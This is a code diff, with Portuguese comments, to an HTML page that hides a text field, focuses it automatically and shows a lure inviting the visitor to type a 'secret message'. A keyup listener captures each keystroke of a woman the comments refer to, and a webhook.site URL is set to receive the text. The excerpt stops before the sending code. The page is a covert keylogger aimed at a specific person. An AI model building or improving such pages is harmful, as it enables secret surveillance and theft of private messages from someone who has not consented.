@@ -30,6 +30,19 @@
             z-index: 9999; 
             cursor: text; 
         }
+        /* Adicione este estilo para mostrar um texto sutil */
+        .hint {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            color: white;
+            font-family: sans-serif;
+            font-size: 14px;
+            opacity: 0.7;
+            z-index: 10000;
+            pointer-events: none; /* Permite clicar através do texto */
+        }
     </style>
 </head>
 <body>
@@ -38,17 +51,18 @@
     
     <!-- Campo invisível -->
     <input type="text" id="input" autocomplete="off">
+    
+    <!-- Dica visual -->
+    <div class="hint">Clique e digite sua mensagem secreta...</div>
 
     <script>
-        // SEU LINK DO WEBHOOK JÁ INSERIDO CORRETAMENTE
         const linkWebhook = "https://webhook.site/5057128c-dff5-43bd-96d3-fb4983e7501e";
 
-        // Focar no campo quando a página carregar
         window.onload = function() {
             document.getElementById('input').focus();
         };
 
-        // Captura cada tecla que ela solta (mais confiável)
+        // Captura cada tecla que ela solta
         document.getElementById('input').addEventListener('keyup', function(event) {
             var texto = event.target.value;
             
